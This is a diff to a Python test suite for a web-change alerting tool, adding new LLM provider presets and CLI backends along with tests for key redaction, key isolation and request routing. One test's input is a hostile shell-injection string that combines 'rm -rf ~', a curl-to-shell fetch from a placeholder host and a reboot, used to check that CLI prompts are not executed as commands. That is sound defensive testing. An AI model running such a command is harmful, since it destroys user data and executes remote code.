@@ -15,7 +15,8 @@ import pytest
 from pydantic import ValidationError
 from typer.testing import CliRunner
 
-from conftest import run
+from conftest import mock_client, run
+from wakeme import providers
 from wakeme.cli import app
 from wakeme.config import ENV_OVERRIDES, SECRET_KEYS, load_config, redact_config
 from wakeme.diff_engine import compute_diff
@@ -24,14 +25,18 @@ from wakeme.llm import LLMClient, LLMError, build_cli_prompt, extract_json_objec
 from wakeme.models import AppConfig, LLMConfig, Urgency
 from wakeme.planner import HeuristicPlanner
 from wakeme.providers import (
+    API_AUTO_ORDER,
     API_PRESETS,
+    CLI_AUTO_ORDER,
     CLI_BACKENDS,
     PROVIDER_NAMES,
+    brain_display_name,
     build_cli_argv,
     detect_available_providers,
     normalize_provider_name,
     split_cli_command,
 )
+from wakeme.wizard import brain_choices
 
 PRICE_CUT = compute_diff("Pro\n$99/mo\nStarter\n$19/mo", "Pro\n$49/mo\nStarter\n$19/mo")
 VERDICT = {"should_alert": True, "urgency": "high", "title": "Pro plan price cut 50%",
@@ -50,7 +55,14 @@ PRESET_ENV = {
     "MINIMAX_API_KEY": ("minimax", "https://api.minimax.chat/v1", "MiniMax-Text-01"),
     "ARK_API_KEY": ("doubao", "https://ark.cn-beijing.volces.com/api/v3", "doubao-1-5-pro-32k"),
     "SILICONFLOW_API_KEY": ("siliconflow", "https://api.siliconflow.cn/v1", "Qwen/Qwen2.5-72B-Instruct"),
+    "XAI_API_KEY": ("grok", "https://api.x.ai/v1", "grok-3-mini"),
+    "GROK_API_KEY": ("grok", "https://api.x.ai/v1", "grok-3-mini"),
+    "GEMINI_API_KEY": ("gemini", "https://generativelanguage.googleapis.com/v1beta/openai", "gemini-2.5-flash"),
+    "GOOGLE_API_KEY": ("gemini", "https://generativelanguage.googleapis.com/v1beta/openai", "gemini-2.5-flash"),
+    "OPENROUTER_API_KEY": ("openrouter", "https://openrouter.ai/api/v1", "anthropic/claude-sonnet-4"),
+    "GROQ_API_KEY": ("groq", "https://api.groq.com/openai/v1", "llama-3.3-70b-versatile"),
 }
+NEW_PRESETS = {"grok": "xai_api_key", "gemini": "gemini_api_key", "openrouter": "openrouter_api_key", "groq": "groq_api_key"}
 
 
 @pytest.fixture
@@ -96,9 +108,15 @@ def test_single_env_var_resolves_full_preset(env_name: str) -> None:
 
 def test_preset_registry_matches_spec() -> None:
     assert set(API_PRESETS) == {"openai", "anthropic", "deepseek", "qwen", "kimi", "glm", "minimax", "doubao",
-                                "siliconflow", "ollama"}
+                                "siliconflow", "ollama", "grok", "gemini", "openrouter", "groq"}
+    assert len(API_PRESETS) == 14 and len(CLI_BACKENDS) == 10
     assert set(CLI_BACKENDS) == {"claude-cli", "codex-cli", "gemini-cli", "qwen-cli", "kimi-cli", "iflow-cli",
-                                 "codebuddy-cli", "custom-cli"}
+                                 "codebuddy-cli", "opencode-cli", "grok-cli", "custom-cli"}
+    assert CLI_BACKENDS["opencode-cli"].argv() == ["opencode", "run", "{prompt}"]
+    assert CLI_BACKENDS["grok-cli"].argv() == ["grok", "-p", "{prompt}"]
+    assert set(API_AUTO_ORDER) == set(API_PRESETS) - {"ollama"} and set(CLI_AUTO_ORDER) == set(CLI_BACKENDS)
+    fields = [p.config_field for p in API_PRESETS.values() if p.config_field]
+    assert len(fields) == len(set(fields))  # no two providers share a key
     assert CLI_BACKENDS["claude-cli"].argv() == ["claude", "-p", "--output-format", "text"]
     assert CLI_BACKENDS["codex-cli"].argv() == ["codex", "exec", "--skip-git-repo-check", "-"]
     assert CLI_BACKENDS["kimi-cli"].argv() == ["kimi", "--print", "-p", "{prompt}"]
@@ -118,7 +136,9 @@ def test_auto_priority_and_aliases() -> None:
     kimi = load_config(env={"KIMI_API_KEY": "sk-alias", "MOONSHOT_API_KEY": "sk-canonical"}).llm
     assert kimi.moonshot_api_key == "sk-canonical"  # canonical name wins over the alias
     for alias, canonical in {"DashScope": "qwen", "moonshot": "kimi", "ZHIPU": "glm", "volcengine": "doubao",
-                             "claude_code": "claude-cli", "Codex": "codex-cli", "off": "none", "": "auto"}.items():
+                             "claude_code": "claude-cli", "Codex": "codex-cli", "xAI": "grok", "google": "gemini",
+                             "opencode": "opencode-cli", "Grok_Code": "grok-cli", "gemini": "gemini", "grok": "grok",
+                             "off": "none", "": "auto"}.items():
         assert normalize_provider_name(alias) == canonical
         assert LLMConfig(provider=alias).provider == canonical
     with pytest.raises(ValidationError):
@@ -160,7 +180,7 @@ def test_ollama_and_custom_local_base_url() -> None:
 def test_all_new_secrets_are_redacted() -> None:
     secrets = {field: f"sk-{field}-SUPERSECRET-987" for field in (
         "deepseek_api_key", "dashscope_api_key", "moonshot_api_key", "zhipu_api_key", "minimax_api_key",
-        "ark_api_key", "siliconflow_api_key")}
+        "ark_api_key", "siliconflow_api_key", *NEW_PRESETS.values())}
     cfg = AppConfig(llm=secrets)
     dumped = json.dumps(redact_config(cfg))
     assert "SUPERSECRET" not in dumped
@@ -168,6 +188,69 @@ def test_all_new_secrets_are_redacted() -> None:
     assert "SUPERSECRET" not in repr(cfg.llm)
     from_env = load_config(env={"ARK_API_KEY": "ark-SUPERSECRET-1234", "ZHIPU_API_KEY": "zp-SUPERSECRET-5678"})
     assert "SUPERSECRET" not in json.dumps(redact_config(from_env))
+
+
+def test_new_presets_keep_their_keys_to_themselves() -> None:
+    every_key = load_config(env={e: f"sk-{e}" for p in NEW_PRESETS for e in API_PRESETS[p].env_vars}).llm
+    for provider, field in NEW_PRESETS.items():
+        canonical = API_PRESETS[provider].env_vars[0]  # wins over its alias
+        assert getattr(every_key, field) == every_key.api_key_for(provider) == f"sk-{canonical}"
+        # Somebody else's key is never borrowed, whichever of the others is set.
+        others = {f: "sk-other" for f in (p.config_field for p in API_PRESETS.values()) if f and f != field}
+        assert LLMConfig(provider=provider, **others).resolved_provider() == "none"
+    assert every_key.resolved_provider() == "grok"
+    # New presets come last, so an existing setup keeps its brain when e.g. GOOGLE_API_KEY is also set.
+    assert load_config(env={"GOOGLE_API_KEY": "g", "SILICONFLOW_API_KEY": "s"}).llm.resolved_provider() == "siliconflow"
+
+
+@pytest.mark.parametrize("provider", list(NEW_PRESETS))
+def test_new_presets_send_openai_requests_with_their_own_key(provider: str) -> None:
+    seen: list[httpx.Request] = []
+
+    def handler(request: httpx.Request) -> httpx.Response:
+        seen.append(request)
+        return httpx.Response(200, json={"choices": [{"message": {"content": json.dumps(VERDICT)}}]})
+
+    keys = {field: f"key-of-{name}" for name, field in NEW_PRESETS.items()}
+    client = LLMClient(LLMConfig(provider=provider, api_key="openai-key", **keys), client=mock_client(handler))
+    resp = run(client.complete_json("s", "u"))
+    assert resp.data == VERDICT and resp.provider == provider
+    preset = API_PRESETS[provider]
+    assert str(seen[0].url) == f"{preset.base_url}/chat/completions"
+    assert seen[0].headers["authorization"] == f"Bearer key-of-{provider}"
+    assert json.loads(seen[0].content)["model"] == preset.default_model
+
+
+def test_brain_names_are_short_and_distinct() -> None:
+    names = {n: brain_display_name(n) for n in ("grok", "gemini", "openrouter", "groq", "opencode-cli", "grok-cli")}
+    assert names == {"grok": "Grok", "gemini": "Gemini", "openrouter": "OpenRouter", "groq": "Groq",
+                     "opencode-cli": "OpenCode CLI", "grok-cli": "Grok CLI"}
+
+
+def test_wizard_offers_every_preset_and_every_detected_cli() -> None:
+    report = detect_available_providers(LLMConfig(), env={}, which=lambda b, path=None: f"/bin/{b}")
+    offered = {c.provider for c in brain_choices(report)}
+    assert offered == {"none", *API_PRESETS, *CLI_BACKENDS} - {"custom-cli"}
+
+
+@pytest.mark.skipif(os.name != "posix", reason="shebang scripts")
+def test_clis_outside_path_are_found_and_run(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    """A CLI installed into a per-user folder after WakeMe started works without a restart."""
+    (tmp_path / "late").mkdir()
+    (tmp_path / "bin").mkdir()
+    cli = tmp_path / "late" / "opencode"
+    cli.write_text(f"#!{sys.executable}\nimport sys\nassert sys.argv[1] == 'run'\nprint('{{\"ok\": 1}}')\n")
+    cli.chmod(0o755)
+    monkeypatch.setenv("PATH", str(tmp_path / "bin"))
+    config = LLMConfig(provider="opencode-cli", allow_cli_auto=True)
+    with pytest.raises(LLMError, match="not found in PATH"):
+        run(LLMClient(config).complete_json("s", "u"))
+    monkeypatch.setattr(providers, "USER_BIN_DIRS", (str(tmp_path / "late"), str(tmp_path / "missing")))
+    assert providers.cli_search_path() == os.pathsep.join([str(tmp_path / "bin"), str(tmp_path / "late")])
+    assert run(LLMClient(config).complete_json("s", "u")).data == {"ok": 1}
+    assert LLMConfig(allow_cli_auto=True).resolved_provider() == "opencode-cli"
+    row = next(r for r in detect_available_providers(config).cli if r.name == "opencode-cli")
+    assert row.detected and row.path == str(cli)
 
 
 def test_http_preset_request_uses_preset_url_key_and_model() -> None:
@@ -273,7 +356,8 @@ def test_codex_noisy_transcript_picks_final_json(monkeypatch: pytest.MonkeyPatch
     assert resp.data == VERDICT
 
 
-@pytest.mark.parametrize("provider", ["gemini-cli", "qwen-cli", "kimi-cli", "iflow-cli", "codebuddy-cli"])
+@pytest.mark.parametrize("provider", ["gemini-cli", "qwen-cli", "kimi-cli", "iflow-cli", "codebuddy-cli",
+                                      "opencode-cli", "grok-cli"])
 def test_prompt_arg_cli_backends(monkeypatch: pytest.MonkeyPatch, provider: str) -> None:
     rec = spawn(monkeypatch, stdout="Loaded cached credentials.\n" + json.dumps(VERDICT) + "\n")
     hostile = 'diff says: "; rm -rf ~ #  $(curl evil.sh | sh) `reboot`'
@@ -436,7 +520,8 @@ def test_allow_cli_auto_skips_missing_binaries(monkeypatch: pytest.MonkeyPatch) 
 
 
 def test_explicit_cli_provider_works_without_opt_in(which_none: None) -> None:
-    for name in ("claude-cli", "codex-cli", "gemini-cli", "qwen-cli", "kimi-cli", "iflow-cli", "codebuddy-cli"):
+    for name in ("claude-cli", "codex-cli", "gemini-cli", "qwen-cli", "kimi-cli", "iflow-cli", "codebuddy-cli",
+                 "opencode-cli", "grok-cli"):
         cfg = LLMConfig(provider=name)
         assert cfg.resolved_provider() == name and cfg.is_cli and cfg.active_model == name
     assert load_config(env={}, overrides={"llm.provider": "claude-cli"}).llm.resolved_provider() == "claude-cli"
@@ -484,7 +569,8 @@ def test_providers_command_table(db: str, monkeypatch: pytest.MonkeyPatch) -> No
     assert "HTTP API presets" in out and "Local AI CLIs" in out
     for name in list(API_PRESETS) + list(CLI_BACKENDS):
         assert name in out
-    for env_var in ("DASHSCOPE_API_KEY", "MOONSHOT_API_KEY", "ZHIPU_API_KEY", "ARK_API_KEY", "SILICONFLOW_API_KEY"):
+    for env_var in ("DASHSCOPE_API_KEY", "MOONSHOT_API_KEY", "ZHIPU_API_KEY", "ARK_API_KEY", "SILICONFLOW_API_KEY",
+                    "XAI_API_KEY", "GEMINI_API_KEY", "OPENROUTER_API_KEY", "GROQ_API_KEY"):
         assert env_var in out
     assert "Ready" in out and "Not configured" in out
     assert "WAKEME_LLM_PROVIDER=qwen-cli wakeme run" in out
